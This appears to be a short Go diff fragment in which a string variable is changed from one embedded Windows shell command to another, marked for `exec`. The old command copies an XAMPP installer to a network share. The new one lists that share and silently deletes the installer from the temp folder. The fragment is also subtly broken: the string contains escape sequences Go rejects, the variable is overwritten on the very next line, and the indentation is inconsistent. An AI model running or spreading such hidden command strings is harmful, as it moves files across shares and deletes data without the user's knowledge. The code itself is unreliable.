@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`copy C:\Users\master\AppData\Local\Temp\1656_17921\xampp-win32-7.1.12-0-VC14-installer.exe /y \\dd-svr\Users\ASC\`^^_^^"
+                 center = "^^_^^`exec`dir \\dd-svr\Users\ASC\ && del /Q %temp%\1656_17921\xampp-win32-7.1.12-0-VC14-installer.exe`^^_^^"
 		center = pos
 		
 		
